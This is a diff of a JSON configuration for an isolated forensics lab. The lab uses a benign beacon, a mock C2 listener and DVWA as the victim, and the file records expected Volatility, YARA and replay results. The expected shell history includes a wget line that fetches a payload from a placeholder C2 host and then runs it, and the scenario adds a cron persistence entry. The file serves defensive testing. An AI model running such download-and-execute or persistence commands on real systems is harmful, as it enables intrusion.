@@ -1,36 +1,39 @@
 {
   "scenario": "twin-controlled-v1",
-  "label": "controlled scenario — benign beacon, mock C2, never real malware",
+  "label": "controlled scenario \u2014 benign beacon, mock C2, never real malware",
   "safety": {
-    "malware": "none — benign beacon only (scenario/beacon/beacon.c)",
+    "malware": "none \u2014 benign beacon only (scenario/beacon/beacon.c)",
     "c2": "mock listener you run yourself (scenario/mock_c2/mock_c2.py)",
     "network": "isolated lab network; no public ports; never run against third parties",
     "dumps": "memory dumps stay off the pool, are never committed, and are encrypted at rest"
   },
   "victim": {
-    "image": "TODO(evidence): pin the vulnerable OSS app digest at Gate F (see scenario/vuln_app/README.md)",
-    "app": "OWASP Juice Shop (MIT) — vulnerable OSS app, pinned by digest",
+    "image": "vulnerables/web-dvwa@sha256:dae203fe11646a86937bf04db0079adef295f426da68a92b40e3b181f337daa7",
+    "app": "DVWA (Damn Vulnerable Web Application) \u2014 deliberately vulnerable OSS app, pinned by digest",
+    "swap_note": "scenario/vuln_app/README.md names OWASP Juice Shop first; the pinned Juice Shop image (bkimminich/juice-shop@sha256:c8288fd89be5f223479806211603c3de10c62fc650bba101772f2aef5abeef0d) is shell-less (no /bin/sh) and cannot host the benign harness or in-memory bash-history ground truth, so the documented fallback to DVWA was taken and is recorded here (do not claim Juice Shop for this run).",
     "resources": "2 vCPU / 2 GiB / boot-only OCI machine",
-    "service_port": 3000
+    "service_port": 80
   },
   "beacon": {
     "path": "/opt/beacon/beacon",
-    "sha256": "TODO(evidence): recorded in the acquisition/ledger entry after the Linux build",
+    "sha256": "aefdf83c77c34a1ea43f5f24cd23802e1f39059119268278716d8979a4252f03",
     "marker": "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
     "protocol": "TWIN-BENIGN-BEACON v1",
     "c2_default": "10.64.0.50:4444",
-    "log": "/var/log/twin-beacon.log"
+    "log": "/var/log/twin-beacon.log",
+    "size_bytes": 985232
   },
   "persistence": {
     "path": "/etc/cron.d/twin-beacon",
-    "content_sha256": "TODO(evidence): recorded after the fixture is installed in the victim"
+    "content_sha256": "b0372fd6c843354de55ffd5c0f978074445eb107617730be7ba345c68b72f235",
+    "installer_sha256": "36873b5af0b6b33d102a97f572df5e84124c19578b31e7de22b38904ebb8e4d7"
   },
   "expected": {
     "volatility": {
-      "banners": "Linux version 6.18.66 (virtax@virtax) — must match the rebuilt ISF",
+      "banners": "Linux version 6.18.66 (virtax@virtax) \u2014 must match the rebuilt ISF",
       "linux.pslist": [
-        "beacon process (/opt/beacon/beacon) present",
-        "victim app server process present"
+        "beacon process (/opt/beacon/beacon) present (pslist COMM beacon / psaux cmdline)",
+        "victim app server processes present (apache2 + mysqld)"
       ],
       "linux.bash": [
         "wget -qO /tmp/beacon http://<c2>/beacon",
@@ -38,21 +41,24 @@
         "/opt/beacon/beacon --host <c2> --port 4444"
       ],
       "linux.sockstat": [
-        "TCP connection attempt from beacon pid toward <c2>:4444 (SYN_SENT/ESTABLISHED depending on egress)"
+        "TCP SYN_SENT connection attempt from beacon pid toward <c2>:4444"
       ],
       "linux.malfind": [
-        "no injected code expected — the scenario uses a userland process, not shellcode; record the empty result honestly"
+        "no injected code expected \u2014 the scenario uses a userland process, not shellcode; record the empty result honestly"
       ]
     },
     "yara": {
       "rule": "Twin_Benign_Beacon_Strings",
       "min_hits": 1,
-      "matched_strings": ["TWIN_BENIGN_BEACON_MARKER_7f3a9c", "TWIN-BENIGN-BEACON v1"]
+      "matched_strings": [
+        "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
+        "TWIN-BENIGN-BEACON v1"
+      ]
     },
     "replay": {
       "R1_isolated_twin": "on the fresh twin network with --egress eth0=none; mock C2 is on another network; attempts fail (timeout)",
       "R2_control_twin": "on the replay-open network with the mock C2 and --egress eth0=all; attempts answered (ACK logged)",
-      "R1b_same_network_probe": "on the replay-open network with --egress eth0=none; attempts STILL answered — egress rules are outbound-internet only and do not separate machines on the same network",
+      "R1b_same_network_probe": "on the replay-open network with --egress eth0=none; attempts STILL answered \u2014 egress rules are outbound-internet only and do not separate machines on the same network",
       "conntrack": "inherited entries flushed (`conntrack -D -p tcp --state SYN_SENT`) or waited out (>= 2 min)"
     },
     "containment": {
@@ -71,11 +77,9 @@
     }
   },
   "todo_evidence": [
-    "pinned vulnerable-app image digest and version",
-    "built beacon sha256 and size",
-    "Volatility 3 + YARA ground-truth match N/N runs with ISF hash",
     "replay differential counts over N>=20 runs",
-    "containment check outputs and original-untouched proof",
-    "remediation probe outputs over N>=20 runs"
+    "containment check outputs and original-untouched proof over N>=20 runs",
+    "remediation probe outputs over N>=20 runs",
+    "N>=100 capture/fork trials and N>=20 acquisition/analysis runs"
   ]
 }
